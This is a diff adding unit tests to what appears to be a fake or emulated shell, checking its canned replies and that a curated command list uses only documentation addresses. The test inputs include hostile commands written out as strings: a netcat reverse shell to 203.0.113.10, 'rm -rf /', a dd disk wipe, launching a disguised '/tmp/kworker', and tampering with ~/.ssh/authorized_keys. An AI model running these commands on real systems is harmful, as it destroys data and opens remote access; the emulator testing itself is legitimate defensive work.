@@ -137,5 +137,52 @@ class Misc(unittest.TestCase):
         self.assertIsNone(sh.answer("late"))
 
 
+class ReviewFixes(unittest.TestCase):
+    """Replies fixed while reviewing the curated commands (2026-11-10)."""
+
+    def test_id_for_other_accounts(self):
+        sh = Shell()
+        self.assertEqual(sh("id daemon"), "uid=1(daemon) gid=1(daemon) groups=1(daemon)")
+        self.assertEqual(sh("id nosuch"), "id: 'nosuch': no such user")
+        self.assertEqual(sh("id root"), "uid=0(root) gid=0(root) groups=0(root)")
+
+    def test_rm_root_failsafe(self):
+        sh = Shell()
+        self.assertEqual(sh("rm -rf /"), "rm: it is dangerous to operate recursively on '/'\n"
+                                          "rm: use --no-preserve-root to override this failsafe")
+        self.assertEqual(sh.status, 1)
+
+    def test_substitution_errors_reach_the_terminal(self):
+        sh = Shell()
+        self.assertEqual(sh("echo x$(cat /nope)y"), "cat: /nope: No such file or directory\nxy")
+        self.assertEqual(sh("for h in $(cat hosts.txt); do ssh root@$h id; done"),
+                         "cat: hosts.txt: No such file or directory")
+
+    def test_tool_errors(self):
+        sh = Shell()
+        self.assertTrue(sh("nc -e /bin/sh 203.0.113.10 4444").startswith("nc: invalid option -- 'e'\nusage: nc"))
+        self.assertEqual(sh("setsid /tmp/kworker"), "setsid: failed to execute /tmp/kworker: No such file or directory")
+        self.assertEqual(sh("dd if=/dev/zero of=/dev/nvme0n1 bs=1M"), "dd: failed to open '/dev/nvme0n1': Permission denied")
+        self.assertEqual(sh("chattr -ia ~/.ssh/authorized_keys"), "")     # no i/a change: allowed
+
+
+class CuratedSource(unittest.TestCase):
+    def test_curated_lines_are_documentation_addresses_only(self):
+        import re
+        path = os.path.join(os.path.dirname(__file__), "..", "insight_data", "curated_commands.txt")
+        with open(path, encoding="utf-8") as f:
+            lines = [ln for ln in f.read().split("\n") if ln.strip() and not ln.startswith("#")]
+        self.assertGreater(len(lines), 100)
+        for ln in lines:
+            for ip in re.findall(r"\b\d{1,3}(?:\.\d{1,3}){3}\b", ln):
+                self.assertTrue(ip.startswith(("192.0.2.", "198.51.100.", "203.0.113.")), ln)
+            hosts = (re.findall(r"https?://([^/:\s\"']+)", ln)
+                     + re.findall(r"\w@([A-Za-z][\w.-]*\.[A-Za-z]+)\b", ln)
+                     + re.findall(r"\b([a-z][\w-]*\.[a-z][\w.-]*):\d+", ln))
+            for host in hosts:
+                if not re.fullmatch(r"[\d.]+", host):
+                    self.assertTrue(host.endswith(".example"), (host, ln))
+
+
 if __name__ == "__main__":
     unittest.main()
